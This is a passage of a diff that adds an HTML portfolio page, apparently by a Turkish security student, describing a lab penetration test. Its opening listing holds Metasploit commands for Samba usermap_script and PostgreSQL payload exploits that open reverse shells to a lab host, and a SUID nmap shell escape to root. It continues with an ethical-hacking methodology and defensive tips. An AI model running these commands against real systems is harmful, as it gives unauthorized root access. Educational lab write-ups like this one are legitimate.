+set RHOSTS <span class="cv">10.0.2.3</span>  ;  exploit
+
+<span class="cm"># Samba açığı</span>
+use exploit/multi/samba/usermap_script
+set RHOSTS <span class="cv">10.0.2.3</span>  ;  set LHOST <span class="cv">10.0.2.10</span>  ;  exploit
+whoami  <span class="co">→ root ✔</span>
+
+<span class="cm"># PostgreSQL açığı</span>
+use exploit/linux/postgres/postgres_payload
+set RHOSTS <span class="cv">10.0.2.3</span>  ;  set LHOST <span class="cv">10.0.2.10</span>  ;  exploit <span class="cf">-j -z</span>
+
+<span class="cm"># Yetki yükseltme (SUID yöntemi)</span>
+find / <span class="cf">-perm -u=s -type f</span> 2>/dev/null   <span class="co">→ /usr/bin/nmap bulundu</span>
+nmap --interactive
+!sh
+whoami  <span class="co">→ root ✔</span></code></div>
+      </div>
+    </div>
+
+  </div>
+</div></section>
+
+<!-- METODOLOJİ -->
+<section id="metodoloji"><div class="container">
+  <div class="sh"><span class="sn">// 06</span><h2 class="st">Etik Hacker Metodolojisi</h2><div class="sl"></div></div>
+  <div class="acc-group">
+
+    <div class="acc open" data-acc>
+      <button class="acc-btn"><span class="arr">▶</span><span class="albl">Penetrasyon Testi Aşamaları</span><span class="abadge g">FRAMEWORK</span></button>
+      <div class="acc-body">
+        <div class="tline">
+          <div class="ti"><div class="tn">AŞAMA 01</div><div class="tt">İzin Alma</div><div class="td">Yazılı izin alınır. Kapsam ve hedefler belirlenir. İzinsiz test yasaldışıdır.</div></div>
+          <div class="ti"><div class="tn">AŞAMA 02</div><div class="tt">Bilgi Toplama</div><div class="td">OSINT, DNS, Nmap taraması, port ve servis tespiti.</div></div>
+          <div class="ti"><div class="tn">AŞAMA 03</div><div class="tt">Zafiyet Tespiti</div><div class="td">Nessus, OpenVAS ile otomatik tarama ve manuel analiz.</div></div>
+          <div class="ti"><div class="tn">AŞAMA 04</div><div class="tt">Sömürme (Exploitation)</div><div class="td">Açıklar Metasploit ile kontrollü biçimde kullanılır.</div></div>
+          <div class="ti"><div class="tn">AŞAMA 05</div><div class="tt">Yetki Yükseltme</div><div class="td">SUID, kernel açığı veya yanlış konfigürasyonla root alınır.</div></div>
+          <div class="ti"><div class="tn">AŞAMA 06</div><div class="tt">Raporlama</div><div class="td">Açıklar, etkileri ve çözüm önerileri teknik rapor olarak sunulur.</div></div>
+        </div>
+      </div>
+    </div>
+
+    <div class="acc" data-acc>
+      <button class="acc-btn"><span class="arr">▶</span><span class="albl">Korunma Yöntemleri</span><span class="abadge b">SAVUNMA</span></button>
+      <div class="acc-body">
+        <div class="grid">
+          <div class="card"><div class="ci">🔍</div><div class="ct">Dosya Kontrolü</div><div class="cd">Şüpheli dosyaların özelliklerine bak. Unicode ile gizlenen uzantılara dikkat et.</div></div>
+          <div class="card"><div class="ci">📡</div><div class="ct">ARP Tablosu</div><div class="cd"><code>arp -a</code> ile kontrol et. Aynı MAC'e iki farklı IP varsa ARP Spoofing var demektir.</div></div>
+          <div class="card"><div class="ci">🛡️</div><div class="ct">Güncel Yazılım</div><div class="cd">İşletim sistemi ve uygulamaları her zaman güncel tut.</div></div>
+          <div class="card"><div class="ci">🔐</div><div class="ct">Güçlü Kimlik Doğ.</div><div class="cd">Uzun şifreler + 2FA. Telnet yerine SSH, HTTP yerine HTTPS kullan.</div></div>
+          <div class="card"><div class="ci">📧</div><div class="ct">Phishing Farkındalığı</div><div class="cd">Tanımadığın linkler tıklama. Giriş sayfasının URL'ini mutlaka kontrol et.</div></div>
+          <div class="card"><div class="ci">🤖</div><div class="ct">Malware Türleri</div><div class="cd">Ransomware, Spyware, Worm, Trojan, Botnet — farkındalık ilk savunma hattıdır.</div></div>
+        </div>
+      </div>
+    </div>
+
+  </div>
+</div></section>
+
+<!-- FOOTER -->
+<footer>
+  <div class="fn">MUSA İBRAHİMOĞLU</div>
+  <div class="fd"></div>
+  <div class="fs">Işık Üniversitesi · Bilişim Güvenliği Teknolojisi · 2025</div>
+  <div class="fs" style="margin-top:.4rem;font-size:.6rem">[ Tüm uygulamalar izole sanal ortamda etik çerçevede gerçekleştirilmiştir ]</div>
+</footer>
+
+<script>
+(function(){
+  document.querySelectorAll('[data-acc]').forEach(function(item){
+    item.querySelector('.acc-btn').addEventListener('click',function(){
+      var open=item.classList.contains('open');
+      item.closest('.acc-group').querySelectorAll('[data-acc].open').forEach(function(s){
+        s.classList.remove('open');
+        s.querySelector('.acc-btn').setAttribute('aria-expanded','false');
+      });
+      if(!open){item.classList.add('open');item.querySelector('.acc-btn').setAttribute('aria-expanded','true');}
+    });
+  });
+})();
+</script>
+</body>
+</html>
